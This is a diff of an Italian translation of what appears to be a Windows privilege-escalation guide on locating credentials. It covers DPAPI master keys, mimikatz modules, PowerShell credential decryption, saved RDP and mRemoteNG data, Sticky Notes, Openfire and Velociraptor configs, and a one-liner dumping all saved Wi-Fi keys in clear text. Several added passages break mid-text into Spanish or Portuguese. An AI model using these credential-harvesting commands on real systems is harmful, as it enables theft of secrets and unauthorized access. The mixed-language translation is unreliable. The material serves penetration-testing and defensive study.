-Le chiavi RSA utente cifrate tramite DPAPI vengono archiviate nella directory `%APPDATA%\Microsoft\Protect\{SID}`, dove `{SID}` rappresenta l'[Identificatore di sicurezza](https://en.wikipedia.org/wiki/Security_Identifier) dell'utente. **La chiave DPAPI, archiviata insieme alla master key che protegge le chiavi private dell'utente nello stesso file**, è in genere composta da 64 byte di dati casuali. (È importante notare che l'accesso a questa directory è limitato: non è possibile elencarne il contenuto con il comando `dir` in CMD, ma è possibile farlo tramite PowerShell.)
+Le chiavi RSA utente crittografate tramite DPAPI sono archiviate nella directory `%APPDATA%\Microsoft\Protect\{SID}`, dove `{SID}` rappresenta l'[identificatore di sicurezza](https://en.wikipedia.org/wiki/Security_Identifier) dell'utente. **La chiave DPAPI, collocata insieme alla chiave master che protegge le chiavi private dell'utente nello stesso file**, è in genere costituita da 64 byte di dati casuali. (È importante notare che l'accesso a questa directory è limitato, impedendo di elencarne il contenuto tramite il comando `dir` in CMD, anche se è possibile farlo tramite PowerShell).
 
 ```bash
 Get-ChildItem  C:\Users\USER\AppData\Roaming\Microsoft\Protect\
 Get-ChildItem  C:\Users\USER\AppData\Local\Microsoft\Protect\
 ```
 
-Puoi usare il **modulo mimikatz** `dpapi::masterkey` con gli argomenti appropriati (`/pvk` o `/rpc`) per decrittarlo.
+Per decrittarla, puoi usare il **modulo di mimikatz** `dpapi::masterkey` con gli argomenti appropriati (`/pvk` o `/rpc`).
 
-I **file di credenziali protetti dalla password principale** si trovano solitamente in:
+I **file delle credenziali protetti dalla password master** si trovano di solito in:
 
 ```bash
 dir C:\Users\username\AppData\Local\Microsoft\Credentials\
@@ -1458,21 +1460,21 @@ Get-ChildItem -Hidden C:\Users\username\AppData\Local\Microsoft\Credentials\
 Get-ChildItem -Hidden C:\Users\username\AppData\Roaming\Microsoft\Credentials\
 ```
 
-Puoi usare il **modulo mimikatz** `dpapi::cred` con il `/masterkey` appropriato per decrittare.\
-Puoi **estrarre molte** **masterkey DPAPI** dalla **memoria** con il modulo `sekurlsa::dpapi` (se sei root).
+Per decrittarli, puoi usare il **modulo di mimikatz** `dpapi::cred` con `/masterkey` appropriato.\
+Puoi **estrarre molte** **chiavi master** DPAPI dalla **memoria** con il modulo `sekurlsa::dpapi` (se disponi dei privilegi di root).
 
 
 {{#ref}}
 dpapi-extracting-passwords.md
 {{#endref}}
 
-### Credenziali PowerShell
+### <span class="translation-source-anchor" id="powershell-credentials"></span>Credenziali di PowerShell
 
-Le **credenziali PowerShell** vengono spesso usate per attività di **scripting** e automazione, come metodo pratico per archiviare credenziali cifrate. Le credenziali sono protette da **DPAPI**, il che in genere significa che possono essere decrittate solo dallo stesso utente sullo stesso computer su cui sono state create.
+Le **credenziali di PowerShell** sono spesso utilizzate per attività di **script** e automazione, come metodo pratico per archiviare credenziali crittografate. Le credenziali sono protette tramite **DPAPI**, il che in genere significa che possono essere decrittate solo dallo stesso utente sullo stesso computer in cui sono state create.
 
-Una credenziale esportata può avere un nome di file o un percorso `.xml` arbitrario. Quando uno script o un inventario di file ne segnala una, individua la directory effettiva del profilo dell'account invece di presumere che sia `C:\Users`: [Windows può collocare i profili altrove](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory). Un file leggibile è solo un indizio; [Windows `Export-Clixml` associa una credenziale cifrata all'utente e al computer che l'hanno esportata](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml), e qualsiasi account recuperato deve avere separatamente diritti validi sul servizio previsto. Esamina prima i percorsi e le ACL, senza mostrare valori cifrati o in chiaro durante la normale enumerazione.
+Una credenziale esportata può avere un nome di file arbitrario o un percorso `.xml`. Quando uno script o un inventario di file ne segnala una, individua la directory effettiva del profilo dell'account invece di presumere che sia `C:\Users`: [Windows può collocare i profili altrove](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory). Un file leggibile è solo un indizio; [Windows `Export-Clixml` associa una credenziale crittografata all'utente e al computer che l'hanno esportata](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml), e qualsiasi account recuperato deve disporre separatamente dei diritti validi sul servizio previsto. Esamina prima i percorsi e gli ACL, senza mostrare valori crittografati o in testo semplice durante la normale enumerazione.
 
-Per **decrittare** le credenziali PS dal file che le contiene, puoi eseguire:
+Per **decrittare** una credenziale PS dal file che la contiene, puoi eseguire:
 
 ```bash
 PS C:\> $credential = Import-Clixml -Path 'C:\pass.xml'
@@ -1485,7 +1487,7 @@ PS C:\htb> $credential.GetNetworkCredential().password
 JustAPWD!
 ```
 
-### Wifi
+### <span class="translation-source-anchor" id="wifi"></span>Wi-Fi
 
 ```bash
 #List saved Wifi using
@@ -1496,42 +1498,42 @@ netsh wlan show profile <SSID> key=clear
 cls & echo. & for /f "tokens=3,* delims=: " %a in ('netsh wlan show profiles ^| find "Profile "') do @echo off > nul & (netsh wlan show profiles name="%b" key=clear | findstr "SSID Cipher Content" | find /v "Number" & echo.) & @echo on*
 ```
 
-### Connessioni RDP salvate
+### <span class="translation-source-anchor" id="saved-rdp-connections"></span>Connessioni RDP salvate
 
-Puoi trovarle in `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers`\
-e in `HKCU\Software\Microsoft\Terminal Server Client\Servers`
+Puoi trovarle in `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers\`\
+e in `HKCU\Software\Microsoft\Terminal Server Client\Servers\`
 
-### Comandi eseguiti di recente
+### <span class="translation-source-anchor" id="recently-run-commands"></span>Comandi eseguiti di recente
 
 ```
 HCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 HKCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 ```
 
-### **Gestione credenziali Desktop remoto**
+### <span class="translation-source-anchor" id="remote-desktop-credential-manager"></span>**Gestione credenziali di Desktop remoto**
 
 ```
 %localappdata%\Microsoft\Remote Desktop Connection Manager\RDCMan.settings
 ```
 
-Usa il modulo `dpapi::rdg` di **Mimikatz** con `/masterkey` appropriata per **decrittare qualsiasi file .rdg**\
-Puoi **estrarre molte DPAPI masterkey** dalla memoria con il modulo `sekurlsa::dpapi` di Mimikatz
+Usa il modulo `dpapi::rdg` di **Mimikatz** con la `/masterkey` appropriata per **decrittografare qualsiasi file .rdg**\
+Puoi **estrarre molte chiavi master DPAPI** dalla memoria con il modulo `sekurlsa::dpapi` di Mimikatz
 
-**mRemoteNG usa un archivio delle connessioni diverso.** Esamina gli XML leggibili in `%APPDATA%\mRemoteNG` e nelle cartelle Documents degli utenti, inclusi i file con nomi comuni come `config.xml`. Identifica lo schema delle connessioni e gli attributi `Password` crittografati prima di considerare un file XML una possibile fonte di credenziali. Il valore memorizzato non è una password DPAPI/RDCMan; il recupero dipende dalle impostazioni di crittografia del file e dall'eventuale uso di una master password personalizzata. Evita di stampare i valori crittografati durante le ricerche estese.
+**mRemoteNG usa un archivio di connessioni diverso.** Esamina i file XML leggibili in `%APPDATA%\mRemoteNG` e nelle cartelle Documenti dell'utente, inclusi i file con nomi comuni come `config.xml`. Individua lo schema delle connessioni e gli attributi `Password` crittografati prima di considerare un file XML come una possibile fonte di credenziali. Il valore memorizzato non è una password DPAPI/RDCMan; il recupero dipende dalle impostazioni di crittografia del file e dall'eventuale uso di una password master personalizzata. Evita di visualizzare i valori crittografati durante un'enumerazione estesa.
 
-**Le esportazioni dei profili di Remote Desktop Plus** possono essere leggibili anche nelle cartelle degli utenti o in una cartella di amministrazione condivisa. Un'esportazione legacy `profiles.xml` contiene voci `Data/Profile` con elementi `ProfileName`, `Password` e `Secure`. Considera un elemento password non vuoto una possibile fonte di credenziali, senza stamparlo né presumere che sia in testo in chiaro: [il fornitore specifica](https://www.donkz.nl/) che la protezione dei profili può essere legata all'account e al computer usati per crearli oppure configurata in modo meno rigoroso. Verifica l'origine del file e le condizioni di recupero prima di farvi affidamento.
+**Le esportazioni dei profili di Remote Desktop Plus** possono essere leggibili anche nelle directory dell'utente o in una cartella di amministrazione condivisa. Un'esportazione legacy `profiles.xml` contiene voci `Data/Profile` con elementi `ProfileName`, `Password` e `Secure`. Considera un elemento password non vuoto come una possibile fonte di credenziali, senza visualizzarlo né presumere che sia in testo semplice: [la documentazione del produttore](https://www.donkz.nl/) indica che la protezione del profilo può essere associata all'account e al computer che lo hanno creato, oppure configurata in modo meno rigoroso. Verifica l'origine del file e le condizioni di recupero prima di farvi affidamento.
 
-### Sticky Notes
+### <span class="translation-source-anchor" id="sticky-notes"></span>Note adesive
 
-Spesso le persone usano l'app StickyNotes sulle workstation Windows per **salvare password** e altre informazioni, senza rendersi conto che si tratta di un file di database. Il file si trova in `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` e vale sempre la pena cercarlo ed esaminarlo.
+Spesso le persone usano l'app Sticky Notes sulle workstation Windows per **salvare password** e altre informazioni, senza rendersi conto che si tratta di un file di database. Questo file si trova in `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` e vale sempre la pena cercarlo ed esaminarlo.
 
-A volte le persone salvano password e altre informazioni nelle applicazioni per le note adesive. L'app Sticky Notes di Microsoft, distribuita come pacchetto, memorizza comunemente le note in `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`; le versioni meno recenti o altre app potrebbero usare altri archivi nel profilo utente, incluso LevelDB. Identifica l'app installata e il formato di archiviazione prima di considerare l'assenza del file SQLite come prova che non esistano note.
+A volte le persone salvano password e altre informazioni nelle app per note adesive. L'app Sticky Notes distribuita da Microsoft memorizza comunemente le note in `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`; le app meno recenti o diverse possono usare altri archivi nel profilo utente, incluso LevelDB. Individua l'app installata e il formato di archiviazione prima di considerare l'assenza di un file SQLite come prova che non ci siano note.
 
-Se Sticky Notes usa il write-ahead logging di SQLite, una copia del solo `plum.sqlite` potrebbe non includere le note confermate di recente. Conserva il corrispondente `plum.sqlite-wal` insieme a una copia coerente del database e includi `plum.sqlite-shm` se disponibile; l'indice di memoria condivisa può essere ricostruito, ma il WAL fa parte dello stato persistente del database. Consulta [la documentazione WAL di SQLite](https://www.sqlite.org/wal.html). Una nota contenente un nome account o una password è solo una possibile fonte di credenziali: verifica separatamente l'account, gli accessi consentiti e l'eventuale riutilizzo della password. Un record crittografato di un password manager richiede inoltre la relativa chiave di decrittazione e un'interpretazione specifica dell'applicazione prima di poter dimostrare l'accesso con privilegi più elevati.
+Se Sticky Notes usa la registrazione write-ahead di SQLite, una copia del solo `plum.sqlite` potrebbe non includere le note confermate di recente. Conserva il corrispondente `plum.sqlite-wal` insieme a una copia coerente del database e includi `plum.sqlite-shm` se disponibile; l'indice nella memoria condivisa può essere ricostruito, ma il WAL fa parte dello stato persistente del database. Consulta [la documentazione WAL di SQLite](https://www.sqlite.org/wal.html). Una nota che contiene il nome di un account o una password è solo un indizio relativo a credenziali: verifica separatamente l’account, gli accessi consentiti e l’eventuale riutilizzo della password. Un record crittografato di un gestore di password richiede inoltre la chiave di decrittazione effettiva e un’interpretazione specifica dell’applicazione prima di poter dimostrare l’accesso con privilegi superiori.
 
 ### AppCmd.exe
 
-**Nota che per recuperare le password da AppCmd.exe devi essere Administrator ed eseguirlo con un livello di integrità elevato.**\
+**Nota: per recuperare le password da AppCmd.exe, devi essere Amministratore ed eseguirlo con un livello di integrità elevato.**\
 **AppCmd.exe** si trova nella directory `%systemroot%\system32\inetsrv\`.\
 Se questo file esiste, è possibile che siano state configurate alcune **credenziali** e che possano essere **recuperate**.
 
@@ -1617,8 +1619,8 @@ function Get-ApplicationHost {
 
 ### SCClient / SCCM
 
-Verifica se esiste `C:\Windows\CCM\SCClient.exe` .\
-Gli installatori vengono **eseguiti con privilegi SYSTEM**; molti sono vulnerabili al **DLL Sideloading (informazioni da** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
+Verifica se esiste `C:\Windows\CCM\SCClient.exe`.\
+I programmi di installazione vengono **eseguiti con i privilegi di SYSTEM**, molti sono vulnerabili al **DLL sideloading (informazioni da** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
 
 ```bash
 $result = Get-WmiObject -Namespace "root\ccm\clientSDK" -Class CCM_Application -Property * | select Name,SoftwareVersion
@@ -1626,68 +1628,68 @@ if ($result) { $result }
 else { Write "Not Installed." }
 ```
 
-## File e Registro (Credenziali)
+## <span class="translation-source-anchor" id="files-and-registry-credentials"></span>File e registro (credenziali)
 
-### Artefatti delle credenziali nel registro degli strumenti di supporto
+### <span class="translation-source-anchor" id="support-tool-registry-credential-artifacts"></span>Artefatti di credenziali nel registro degli strumenti di supporto
 
-Alcune installazioni meno recenti di strumenti di supporto remoto conservano nomi di valori relativi alle password in chiavi fisse del registro dell'applicazione. Per esempio, secondo la [spiegazione del vendor sulle chiavi di registro](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988), nelle versioni precedenti alla 9 `SecurityPasswordAES` identificava una password statica di sessione configurata in TeamViewer. Un indicatore nel nome di un valore è solo uno spunto da verificare: prima di valutare quella credenziale, controlla la versione installata, i dati del valore leggibili, il formato e il comportamento di autenticazione attuale. Per passare da una password di supporto remoto a un account Windows più privilegiato è inoltre necessario che la password sia effettivamente riutilizzata e che l'accesso a quell'account sia autorizzato. Non includere testo cifrato e password recuperate nell'output delle normali attività di enumerazione.
+Alcune installazioni meno recenti di supporto remoto conservano nomi di valori correlati alle password in chiavi di registro fisse dell’applicazione. Ad esempio, secondo la [spiegazione del produttore sulle chiavi di registro](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988), nelle versioni precedenti alla 9 il valore `SecurityPasswordAES` di TeamViewer indicava una password di sessione statica configurata. Un indicatore nel nome di un valore è solo un indizio da verificare: controlla la versione installata, i dati del valore leggibili, il formato e il comportamento di autenticazione corrente prima di valutare quella credenziale. Per passare da una password di supporto remoto a un account Windows con privilegi superiori occorre inoltre verificare che la password sia effettivamente riutilizzata e che si disponga dell’autorizzazione per quell’account. Non includere testo cifrato né password recuperate nei risultati delle normali enumerazioni.
 
-### Fogli di calcolo condivisi con fogli protetti
+### <span class="translation-source-anchor" id="shared-spreadsheets-with-protected-sheets"></span>Fogli di calcolo condivisi con fogli protetti
 
-Se si sospetta che una cartella di lavoro condivisa e leggibile contenga dati di account, distingui la **cifratura del file** dalla protezione del foglio di lavoro o dalle colonne nascoste. [Microsoft afferma](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) che la protezione del foglio di lavoro controlla le modifiche e non è una funzionalità di sicurezza; da sola non dimostra che i contenuti della cartella di lavoro siano cifrati. Esamina solo i file pertinenti a cui sei autorizzato ad accedere ed evita di stampare possibili segreti durante l'enumerazione estesa. Un percorso `.xlsx` leggibile, un foglio protetto o una colonna nascosta, da soli, non dimostrano che esistano credenziali né che un account abbia privilegi superiori; verifica separatamente i dati effettivi e i diritti attuali dell'account.
+Se si sospetta che una cartella di lavoro condivisa e leggibile contenga dati di account, distingui la **crittografia del file** dalla protezione del foglio di lavoro o dalle colonne nascoste. [Microsoft afferma](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) che la protezione del foglio di lavoro controlla le modifiche e non è una funzionalità di sicurezza; da sola non dimostra che il contenuto della cartella di lavoro sia crittografato. Esamina solo i file pertinenti e per i quali sei autorizzato, ed evita di stampare possibili segreti durante un’enumerazione estesa. Un percorso `.xlsx` leggibile, un foglio protetto o una colonna nascosta, da soli, non dimostrano che esistano credenziali né che un account disponga di privilegi superiori; verifica separatamente i dati effettivi e i diritti correnti dell’account.
 
-### Patch delle modifiche conservate dal server CI
+### <span class="translation-source-anchor" id="ci-server-retained-change-patches"></span>Patch delle modifiche conservate dal server CI
 
-Un server CI può conservare le modifiche al codice sorgente inviate nella propria directory dati anche dopo il completamento della build. [TeamCity documenta](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) `system/changes` come area di archiviazione delle modifiche remote; la directory dati può essere configurata e non si trova necessariamente in `ProgramData`. Una patch leggibile può conservare riferimenti rimossi o aggiunti a un file di credenziali, a una chiave di cifratura o a uno script che usa entrambi. Per esempio, un flusso di lavoro PowerShell `ConvertTo-SecureString -Key` richiede la chiave AES oltre alla stringa cifrata; [Microsoft documenta](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) che la chiave viene fornita separatamente. Esamina prima solo i nomi delle patch accessibili, quindi controlla i contenuti pertinenti con la dovuta autorizzazione, senza stampare segreti nell'output delle normali attività di enumerazione. Un percorso di patch, un valore cifrato o un riferimento a una chiave, da soli, non dimostrano che esista una credenziale valida o che sia possibile ottenere accesso con privilegi superiori. Limita gli ACL della directory dati ed evita di inserire segreti nelle modifiche di build.
+Un server CI può conservare le modifiche al codice sorgente inviate nella propria directory dei dati anche al termine della compilazione. [TeamCity documenta](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) `system/changes` come posizione di archiviazione delle modifiche inviate tramite esecuzione remota; la directory dei dati può essere configurata e non si trova necessariamente in `ProgramData`. Una patch leggibile può conservare riferimenti rimossi o aggiunti a un file di credenziali, a una chiave di crittografia o a uno script che usa entrambi. Ad esempio, un flusso di lavoro PowerShell `ConvertTo-SecureString -Key` richiede sia la chiave AES sia la stringa crittografata; [Microsoft documenta](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) che la chiave viene fornita separatamente. Esamina prima solo i nomi delle patch accessibili, quindi controlla i contenuti pertinenti nel rispetto delle autorizzazioni, senza stampare segreti nell'output delle enumerazioni di routine. Un percorso di patch, un valore crittografato o un riferimento a una chiave, da soli, non dimostrano l'esistenza di credenziali valide né l'accesso a privilegi superiori. Limita le ACL delle directory dei dati ed evita di includere segreti nelle modifiche di compilazione.
 
-### Rotazione personalizzata della password dell'amministratore locale
+### <span class="translation-source-anchor" id="custom-local-administrator-password-rotation"></span>Rotazione personalizzata delle password degli amministratori locali
 
-Uno strumento artigianale per la rotazione delle password può memorizzare una password cifrata dell'amministratore locale in un servizio locale, conservando le credenziali del datastore in un file `.env` leggibile o accanto al binario dell'updater. Esamina insieme l'attività pianificata dell'updater, l'account, gli ACL della configurazione, il listener e i permessi del datastore. Un datastore accessibile solo tramite loopback è comunque raggiungibile da un utente locale in possesso di credenziali valide, ma l'autenticazione da sola non dimostra che l'utente abbia i permessi per leggere i record pertinenti. Se il seed di cifratura o il materiale della chiave sono accessibili accanto al testo cifrato, verifica il metodo esatto di derivazione della chiave prima di considerare affidabile la cifratura. Uno schema che deriva deterministicamente una chiave AES da un seed esposto usando [`math/rand`](https://pkg.go.dev/math/rand) di Go non è adatto a proteggere quella password; Go documenta che il pacchetto non è appropriato per la generazione di valori casuali in contesti sensibili alla sicurezza. Prima di considerare una password recuperata come possibile vettore di escalation, verifica che sia attuale e appartenga a un account del gruppo Administrators locale. Un'attività pianificata, un percorso `.env` o un blob cifrato, da soli, non dimostrano nessuna di queste condizioni. Non includere password e materiale delle chiavi nell'output delle normali attività di enumerazione.
+Un sistema artigianale di rotazione delle password può archiviare una password crittografata dell'amministratore locale in un servizio locale, mantenendo le credenziali del datastore in un file `.env` leggibile o accanto al binario di aggiornamento. Esamina insieme l'attività pianificata dell'aggiornatore, l'account, le ACL della configurazione, il listener e le autorizzazioni del datastore. Un datastore accessibile solo tramite loopback resta raggiungibile da un utente locale con credenziali valide, ma la sola autenticazione non dimostra che abbia l'autorizzazione per leggere i record pertinenti. Se il seed di crittografia o il materiale della chiave è accessibile accanto al testo cifrato, esamina l'esatto processo di derivazione della chiave prima di considerare affidabile la crittografia. Uno schema che deriva in modo deterministico una chiave AES da un seed esposto usando Go [`math/rand`](https://pkg.go.dev/math/rand) non è adatto a proteggere quella password; Go documenta che il pacchetto è inappropriato per la generazione di numeri casuali in ambito di sicurezza. Prima di considerare una password recuperata come una possibile via di escalation, verifica che sia attuale e appartenga a un account del gruppo Administrators locale. Un'attività pianificata, un percorso `.env` o un blob crittografato, da soli, non dimostrano nessuna di queste condizioni. Non includere password e materiale delle chiavi nell'output delle enumerazioni di routine.
 
-Usa [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview) per gestire le password degli amministratori locali. L'archiviazione in directory o basata su Entra e i relativi controlli di accesso sono distinti da un datastore locale personalizzato; anche i [ruoli Elasticsearch](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) determinano se un utente autenticato del datastore può leggere un indice specifico.
+Usa [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview) per gestire le password degli amministratori locali. L'archiviazione basata su directory o su Entra e i relativi controlli di accesso sono distinti da un datastore locale personalizzato; anche i [ruoli di Elasticsearch](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) determinano se un utente autenticato del datastore può leggere uno specifico indice.
 
-### Archivi di plugin per server Java e riutilizzo delle credenziali
+### <span class="translation-source-anchor" id="java-server-plugin-archives-and-credential-reuse"></span>Archivi di plugin per server Java e riutilizzo delle credenziali
 
-Alcuni plugin per server Java sono distribuiti come archivi JAR nella directory `plugins` di un server. Un plugin personalizzato leggibile può contenere credenziali di servizio incorporate nella configurazione o nel bytecode. Esamina l'archivio solo se autorizzato e non includere i segreti recuperati nell'output delle normali attività di enumerazione. Il percorso del plugin, da solo, non dimostra che esista un segreto; una password di servizio recuperata consente di ottenere privilegi superiori solo se è valida anche per un account più privilegiato. Controlla gli ACL dei file pertinenti e sostituisci le credenziali riutilizzate con segreti distinti. Consulta la [guida all'installazione dei plugin di PaperMC](https://docs.papermc.io/paper/adding-plugins/) per la struttura delle directory e la [documentazione JAR di Oracle](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) per i contenuti degli archivi.
+Alcuni plugin per server Java sono distribuiti come archivi JAR nella directory `plugins` di un server. Un plugin personalizzato leggibile può contenere una configurazione o bytecode con credenziali di servizio incorporate. Esamina l'archivio solo se autorizzato e non includere i segreti recuperati nell'output delle enumerazioni di routine. Il solo percorso di un plugin non dimostra che esista un segreto; inoltre, una password di servizio recuperata consente di ottenere privilegi superiori solo se è valida anche per un account con privilegi maggiori. Controlla le ACL dei file pertinenti e sostituisci le credenziali riutilizzate con segreti distinti. Consulta la [guida di PaperMC per l’installazione dei plugin](https://docs.papermc.io/paper/adding-plugins/) per la struttura delle directory e la [documentazione di Oracle sui file JAR](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) per il contenuto degli archivi.
 
-### Credenziali del database integrato di Openfire
+### <span class="translation-source-anchor" id="openfire-embedded-database-credentials"></span>Credenciales de la base de datos integrada de Openfire
 
-Un'installazione di Openfire che usa il database integrato può conservare `openfire.script` in `Openfire\embedded-db`. Se l'account corrente può leggerlo, esamina insieme i record `OFUSER` e la proprietà `passwordKey`. La [documentazione del provider utenti](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) di Openfire specifica che le password possono essere memorizzate in testo semplice o cifrate usando una chiave conservata in quella proprietà. Una password recuperata è rilevante per l'escalation solo se è ancora valida per un'identità più privilegiata; il nome del file, da solo, non dimostra né l'accesso in lettura né il riutilizzo delle credenziali. Il percorso è un indizio per l'inventario: non includere i contenuti del database e le credenziali nell'output delle normali attività di enumerazione.
+Una instalación de Openfire que use su base de datos integrada puede guardar `openfire.script` en `Openfire\embedded-db`. Se l'account corrente può leggerlo, esamina insieme i record di `OFUSER` e la proprietà `passwordKey`. La [documentazione di Openfire sui provider di utenti](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) afferma che le password possono essere archiviate in testo semplice o crittografate con una chiave contenuta in quella proprietà. Una password recuperata è rilevante ai fini dell’escalation solo se è ancora valida per un’identità con privilegi superiori; il solo nome del file non dimostra né l’accesso in lettura né il riutilizzo delle credenziali. Il percorso è un indizio per l’inventario, quindi escludi i contenuti del database e le credenziali dai normali risultati di enumerazione.
 
-Il file separato `Openfire\conf\openfire.xml` può rivelare le porte e l'interfaccia di bind configurate per la console di amministrazione anche quando viene usato un database esterno. Openfire associa comunemente la console di amministrazione all'interfaccia loopback; se il listener è attivo, un account locale può comunque raggiungerne l'indirizzo. Verifica insieme il listener effettivo, il ruolo di amministratore autorizzato, i criteri di caricamento dei plugin e l'identità del servizio Openfire. Un amministratore che può installare un plugin potrebbe far eseguire il codice del plugin nel contesto del servizio, che può avere privilegi elevati se il servizio è eseguito come LocalSystem. Una password di account corrispondente o un percorso di configurazione leggibile, da soli, non dimostrano l'accesso alla console di amministrazione né l'esecuzione di codice. Consulta la [guida del vendor all'installazione e alla gestione dei plugin](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) e la [proprietà dell'API per il caricamento dei plugin](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html).
+Il file separato `Openfire\conf\openfire.xml` può rivelare le porte configurate e l’interfaccia di binding della console di amministrazione, anche quando viene utilizzato un database esterno. Openfire associa comunemente la console di amministrazione all’interfaccia di loopback; ciò nonostante, un account locale può raggiungere quell’indirizzo se il servizio è in ascolto. Verifica insieme il listener effettivo, il ruolo di amministratore autorizzato, la politica di caricamento dei plugin e l'identità del servizio Openfire. Un amministratore che può installare un plug-in può far sì che il codice del plug-in venga eseguito nel contesto del servizio, che può disporre di privilegi elevati quando il servizio viene eseguito come LocalSystem. Il fatto che una password corrisponda a quella di un account o che un percorso di configurazione sia leggibile, da solo, non dimostra l’accesso alla console di amministrazione né l’esecuzione di codice. Consulte o [guia de instalação e gerenciamento de plugins](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) do fornecedor e la [propiedad de la API de carga de complementos](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html).
 
-### Configurazione del server di gestione forense
+### <span class="translation-source-anchor" id="forensic-management-server-configuration"></span>Configuración del servidor de administración forense
 
-Le configurazioni del server Velociraptor, comunemente chiamate `server.config.yaml`, possono contenere `CA.private_key` della CA interna. Se un utente con privilegi inferiori può leggere quella chiave, potrebbe essere in grado di creare un certificato client API. La possibilità di ottenere privilegi superiori dipende dai ruoli utente del server, dalla raggiungibilità dell'API e dall'identità con cui vengono eseguiti il server o l'agent di destinazione. Una configurazione client contiene materiale diverso; trovarne una non dimostra di poter accedere alla CA del server. Alcune installazioni mantengono offline la chiave privata della CA, quindi la configurazione leggibile del server potrebbe non contenere la chiave di firma.
+Le configurazioni del server Velociraptor, comunemente denominate `server.config.yaml`, possono contenere la `CA.private_key` della CA interna. Se un utente con privilegi inferiori può leggere quella chiave, potrebbe essere in grado di generare un certificato client API. Se ciò comporti privilegi più elevati dipende dai ruoli utente del server, dalla raggiungibilità dell'API e dall'identità con cui viene eseguito il server o l'agente di destinazione. Una configurazione client contiene informazioni diverse; trovarne una non dimostra di avere accesso alla CA del server. Alcune implementazioni mantengono offline la chiave privata della CA, quindi una configurazione del server leggibile potrebbe non contenere nemmeno la chiave di firma.
 
-Su un server Windows, controlla gli ACL della configurazione del **server** nella directory di installazione e di eventuali copie di backup protette. Una possibile posizione è `%ProgramFiles%\VelociraptorServer\server.config.yaml`; se il percorso configurato per il servizio è diverso, usa quello. Verifica che l'identità corrente possa leggere il file e che `CA.private_key` sia effettivamente presente. Evita di stampare la chiave privata nei log o nell'output delle attività di enumerazione. Il flusso di lavoro `config api_client` del vendor usa la chiave della CA per rilasciare un certificato client, ma è necessario anche un ruolo efficace lato server; crearlo o modificarlo può richiedere l'accesso in scrittura al datastore o un riavvio. Un'identità server privilegiata già esistente può offrire un percorso anche quando non è possibile effettuare tali scritture. Le query API con diritti di esecuzione vengono eseguite nel contesto pertinente del server o dell'agent, che può avere privilegi elevati.
+Su un server Windows, controlla l'ACL della configurazione del **server** nella directory di installazione e di eventuali copie di backup protette. Una possibile posizione è `%ProgramFiles%\VelociraptorServer\server.config.yaml`; se il percorso configurato per il servizio è diverso, usa quello. Verifica che l'identità attuale possa leggere il file e che `CA.private_key` sia effettivamente presente. Evita di stampare la chiave privata nei log o nell'output dell'enumerazione. Il flusso di lavoro `config api_client` del fornitore usa la chiave CA per rilasciare un certificato client, ma è necessario anche un ruolo effettivo lato server; crearne o modificarne uno può richiedere l'accesso in scrittura al datastore o un riavvio. Un'identità server privilegiata già esistente può offrire una via d'accesso anche quando non è disponibile l'accesso in scrittura. Le query API con diritti di esecuzione vengono eseguite nel contesto del server o dell'agente pertinente, che può disporre di privilegi elevati.
 
-Proteggi la configurazione del server e i backup con ACL restrittivi, mantieni offline la chiave di firma della CA quando possibile e limita i ruoli API e l'accesso ai listener. Consulta la [documentazione API di Velociraptor](https://docs.velociraptor.app/docs/server_automation/server_api/) e le [indicazioni sulla configurazione di sicurezza](https://docs.velociraptor.app/docs/deployment/security/).
+Proteggi la configurazione del server e i backup con ACL restrittive, mantieni offline la chiave di firma CA ove possibile e limita i ruoli API e l'accesso ai listener. Consulta la [documentazione API di Velociraptor](https://docs.velociraptor.app/docs/server_automation/server_api/) e le [indicazioni sulla configurazione della sicurezza](https://docs.velociraptor.app/docs/deployment/security/).
 
-### Credenziali PuTTY
+### <span class="translation-source-anchor" id="putty-creds"></span>Credenziali PuTTY
 
 ```bash
